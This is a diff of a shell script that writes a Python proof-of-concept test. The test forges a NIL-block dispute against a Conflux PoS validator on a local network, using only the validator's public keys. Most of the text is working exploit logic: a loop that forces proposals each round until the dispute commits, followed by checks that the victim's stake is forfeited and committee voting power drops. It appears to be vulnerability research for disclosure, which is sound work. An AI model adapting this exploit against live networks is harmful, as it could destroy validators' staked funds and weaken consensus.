@@ -163,7 +163,6 @@ echo "[5/6] Creating Python PoC test..."
 cat > "$ROOT_DIR/integration_tests/tests/test_dispute_forfeit_poc.py" <<'PYTHON_EOF'
 """
 LOCALNET PoC - Conflux PoS Forged-Dispute Stake Forfeiture (Finding 1).
-Forged NIL-block dispute forfeits a validator with no victim key material.
 """
 import os, json, subprocess, time, pytest
 from integration_tests.test_framework.framework_templates import DefaultPoSFramework
@@ -173,7 +172,7 @@ from integration_tests.test_framework.mininode import start_p2p_connection
 
 class DisputeForfeitPoC(DefaultPoSFramework):
     def set_test_params(self):
-        super().set_test_params()  # default config => CIP-173 inert (vulnerable)
+        super().set_test_params()          # default config => CIP-173 inert
 
     def setup_network(self):
         self.setup_nodes()
@@ -189,13 +188,10 @@ def framework_class():
 
 def gen(bls_hex, vrf_hex, epoch, round_num):
     root = os.environ["ROOT_DIR"]
-    tool = None
-    for cand in (
+    tool = next((c for c in (
         os.path.join(root, "build", "release", "dispute_payload_gen"),
         os.path.join(root, "tools", "dispute_payload_gen", "target", "release", "dispute_payload_gen"),
-    ):
-        if os.path.exists(cand):
-            tool = cand; break
+    ) if os.path.exists(c)), None)
     assert tool, "dispute_payload_gen binary not found"
     out = subprocess.run([tool, bls_hex, vrf_hex, str(epoch), str(round_num)],
                          capture_output=True, text=True, check=True)
@@ -208,7 +204,7 @@ def test_dispute_forfeit_poc(network):
     print("\n" + "=" * 80 + "\nFINDING 1: Forged-Dispute Stake Forfeiture\n" + "=" * 80)
 
     client.generate_empty_blocks(60)
-    wait_until(lambda: int(client.pos_status()["epoch"], 0) >= 2, timeout=120)
+    wait_until(lambda: int(client.pos_status()["epoch"], 0) >= 2, timeout=180)
 
     raw = json.load(open(os.path.join(network.options.tmpdir, "initial_nodes.json")))
     infos = raw["initial_nodes"] if isinstance(raw, dict) else raw
@@ -217,84 +213,49 @@ def test_dispute_forfeit_poc(network):
     g = gen(v["bls_key"], v["vrf_key"], epoch, 2)
     victim_addr, payload = g["address"], g["payload"]
 
+    def avail():
+        return int(client.pos_get_account(victim_addr)["status"]["availableVotes"], 0)
+
     print("\n" + "=" * 80 + "\nBEFORE EXPLOIT\n" + "=" * 80)
-    before = client.pos_get_account(victim_addr)["status"]
-    avail_before = int(before["availableVotes"], 0)
+    b = client.pos_get_account(victim_addr)["status"]
     print(f"victim PoS address: {victim_addr}")
-    print(f"  available={avail_before} locked={int(before['locked'],0)} "
-          f"unlocked={int(before['unlocked'],0)} forfeited={int(before['forfeited'],0)}")
+    print(f"  available={int(b['availableVotes'],0)} locked={int(b['locked'],0)} "
+          f"unlocked={int(b['unlocked'],0)} forfeited={int(b['forfeited'],0)}")
     cb = node0.pos_getCommittee()["currentCommittee"]
     power_before = int(cb["totalVotingPower"], 0)
     print(f"  committee members={len(cb['nodes'])} total_power={power_before}")
-    assert avail_before > 0
+    assert avail() > 0
 
-    def chosen(n):
-        try: return n.test_posGetChosenProposal()
-        except Exception: return None
+    print("\n" + "=" * 80 + "\nATTACK - voting stays ON; race force_propose each round\n" + "=" * 80)
+    print("  evidence: 2 fabricated NIL blocks, round-0 QCs, victim PUBLIC keys only")
 
-    print("\n" + "=" * 80 + "\nATTACK - fabricated NIL-block dispute (public keys only)\n" + "=" * 80)
-    # quiesce honest proposing
-    for n in nodes:
-        try: n.test_posStopVoting()
-        except Exception: pass
-    time.sleep(2)
+    landed = False
+    for attempt in range(60):
+        blocks = sorted(client.pos_get_consensus_blocks(),
+                        key=lambda x: int(x["round"], 16), reverse=True)
+        # two highest blocks as parent candidates: one carries the HQC,
+        # the other may still be an uncertified candidate
+        for p in blocks[:2]:
+            parent, pr = p["hash"], int(p["round"], 16)
+            for n in nodes:
+                try:
+                    n.test_posForcePropose(hex(pr + 1), parent, [payload])
+                except Exception:
+                    pass          # node not the eligible VRF proposer this round
+        client.generate_empty_blocks(3)
+        if avail() == 0:
+            print(f"  dispute committed after attempt {attempt + 1}")
+            landed = True
+            break
+        time.sleep(0.2)
 
-    # tip = current chosen, else highest consensus block
-    ch = next((c for c in (chosen(n) for n in nodes) if c), None)
-    if ch:
-        parent, pr = ch["hash"], int(ch["round"], 16)
-    else:
-        b = max(client.pos_get_consensus_blocks(), key=lambda x: int(x["round"], 16))
-        parent, pr = b["hash"], int(b["round"], 16)
-
-    # (1) give the parent a QC so a child can extend it
-    for n in nodes:
-        try: n.test_posForceVoteProposal(parent)
-        except Exception: pass
-    time.sleep(3)
-
-    # (2) force one round: try EVERY node as proposer; keep the one that gets chosen
-    def force_round(parent_hash, r, pl):
-        for n in nodes:
-            try: n.test_posForcePropose(hex(r), parent_hash, pl)
-            except Exception: continue
-            def tip_hash():
-                for m in nodes:
-                    c = chosen(m)
-                    if c and int(c["round"], 16) >= r:
-                        return c["hash"]
-                return None
-            try:
-                wait_until(lambda: tip_hash() is not None, timeout=8)
-            except Exception:
-                continue  # this node was not the eligible proposer; try next
-            bh = tip_hash()
-            for m in nodes:
-                try: m.test_posForceVoteProposal(bh)
-                except Exception: pass
-            time.sleep(2)
-            print(f"  round {r}: forced block {bh[:16]}... ({len(pl)} dispute tx)")
-            return bh
-        raise AssertionError(f"no eligible proposer at round {r}")
-
-    attack_round = pr + 1
-    mal = force_round(parent, attack_round, [payload])
-    # (3) two more consecutive rounds so the 3-chain rule commits `mal`
-    p = mal
-    for i in (1, 2):
-        p = force_round(p, attack_round + i, [])
-
-    client.generate_empty_blocks(10)
-    for n in nodes:
-        try: n.test_posStartVoting(True)
-        except Exception: pass
+    assert landed, "dispute never committed - inspect node0/pos.log"
 
     print("\n" + "=" * 80 + "\nAFTER EXPLOIT\n" + "=" * 80)
-    wait_until(lambda: int(client.pos_get_account(victim_addr)["status"]["availableVotes"], 0) == 0, timeout=120)
-    after = client.pos_get_account(victim_addr)["status"]
-    print(f"  available={int(after['availableVotes'],0)} forfeited={int(after['forfeited'],0)} "
-          f"unlocked={int(after['unlocked'],0)}")
-    assert int(after["availableVotes"], 0) == 0, "victim stake must be forfeited"
+    a = client.pos_get_account(victim_addr)["status"]
+    print(f"  available={int(a['availableVotes'],0)} forfeited={int(a['forfeited'],0)} "
+          f"unlocked={int(a['unlocked'],0)}")
+    assert int(a["availableVotes"], 0) == 0
 
     print("\n" + "=" * 80 + "\nIMPACT - committee at next term\n" + "=" * 80)
     client.generate_empty_blocks(120); time.sleep(5)
@@ -302,8 +263,8 @@ def test_dispute_forfeit_poc(network):
     power_after = int(ca["totalVotingPower"], 0)
     print(f"  committee total_power {power_before} -> {power_after}")
     assert power_after < power_before
-    print("\nRESULT: VULNERABILITY CONFIRMED (forged dispute forfeited a validator, no key material)\n")
-
+    print("\nRESULT: VULNERABILITY CONFIRMED on a 4-node network\n")
+    
 PYTHON_EOF
 
 echo "    Python test created"
